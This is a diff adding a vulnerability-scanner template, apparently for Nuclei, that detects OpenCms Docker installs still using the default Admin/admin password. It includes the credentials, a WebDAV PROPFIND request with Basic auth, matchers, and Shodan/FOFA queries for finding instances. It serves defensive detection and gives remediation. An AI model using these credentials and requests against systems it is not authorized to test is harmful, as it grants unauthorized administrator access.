@@ -1,0 +1,54 @@
+id: opencms-default-login
+
+info:
+  name: OpenCms - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    OpenCms contains a default login caused by the official Docker image setting the Admin password to admin without forcing a change, letting attackers authenticate to the Workplace and the built-in WebDAV servlet with full administrator rights.
+  impact: |
+    Attackers can read, change or publish content in every site, manage users and roles, and install modules, leading to full compromise of the CMS.
+  remediation: |
+    Change the password of the Admin account after installation, for example with the ADMIN_PASSWD or ADMIN_PASSWD_FILE variable of the Docker image.
+  reference:
+    - https://github.com/alkacon/opencms-docker/blob/22.0/README.md
+    - https://github.com/alkacon/opencms-docker/blob/22.0/image/Dockerfile
+    - https://github.com/alkacon/opencms-core/blob/build_22_0_0/webapp/WEB-INF/web.xml
+    - https://github.com/alkacon/opencms-core/blob/build_22_0_0/src/org/opencms/webdav/CmsDavSessionProvider.java
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+    cpe: cpe:2.3:a:alkacon:opencms:*:*:*:*:*:*:*:*
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: alkacon
+    product: opencms
+    shodan-query: cpe:"cpe:2.3:a:alkacon:opencms"
+    fofa-query: title="opencms"
+  tags: opencms,alkacon,default-login
+
+variables:
+  username: "Admin"
+  password: "admin"
+
+http:
+  - raw:
+      - |
+        PROPFIND /webdav/ HTTP/1.1
+        Host: {{Hostname}}
+        Depth: 1
+        Authorization: Basic {{base64(username + ':' + password)}}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains_all(body, "multistatus", "/webdav/system</D:href>", "/webdav/sites</D:href>")'
+          - 'contains(content_type, "xml")'
+          - 'status_code == 207'
+        condition: and
+# digest: 4a0a00473045022100d82b9811f5e121d04354e7d7d00f7f0324aec6effc74eb5af8e43e258062c35f022071c5ec922534cfe61f9b0bbea235f91de6718a19f23357973046466d22adb559:922c64590222798bb761d5b6d8e72950
